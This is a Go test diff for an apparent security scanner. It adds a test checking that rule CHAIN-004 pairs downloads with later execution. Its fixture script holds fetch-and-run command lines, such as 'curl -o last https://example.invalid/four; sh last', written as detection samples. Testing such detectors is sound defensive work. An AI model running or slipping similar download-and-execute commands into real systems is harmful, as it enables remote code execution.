@@ -6,6 +6,7 @@ import (
 	"context"
 	"os"
 	"path/filepath"
+	"strings"
 	"testing"
 
 	"github.com/Kevin-Umali/repyy/internal/model"
@@ -152,6 +153,30 @@ func TestDownloadedPathsAreCorrelatedWithExecution(t *testing.T) {
 				t.Fatalf("downloaded path was not correlated with execution: %+v", findings)
 			}
 		})
+	}
+}
+
+func TestStagedExecutionOverlappingWindows(t *testing.T) {
+	t.Parallel()
+	root := t.TempDir()
+	lines := make([]string, 83)
+	lines[0] = "curl -o first https://example.invalid/one"
+	lines[1] = "wget -O second https://example.invalid/two"
+	lines[2] = "curl -o third https://example.invalid/three"
+	lines[3] = "curl -o late https://example.invalid/late"
+	lines[39] = "bash ./second"
+	lines[40] = "echo ready && ./FIRST; sh ./third"
+	lines[44] = "./late" // One line beyond the search window.
+	lines[82] = "curl -o last https://example.invalid/four; sh last"
+	writeFixture(t, root, "download.sh", strings.Join(lines, "\n"))
+	_, findings := New(Options{}).Scan(t.Context(), root)
+	f, ok := ruleFinding(findings, "CHAIN-004")
+	if !ok || f.Occurrences != 4 || len(f.Locations) != 4 ||
+		f.Locations[0].StartLine != 1 || f.Locations[0].EndLine != 41 ||
+		f.Locations[1].StartLine != 2 || f.Locations[1].EndLine != 40 ||
+		f.Locations[2].StartLine != 3 || f.Locations[2].EndLine != 41 ||
+		f.Locations[3].StartLine != 83 || f.Locations[3].EndLine != 0 {
+		t.Fatalf("unexpected download and execution pairs: %+v", f)
 	}
 }
 
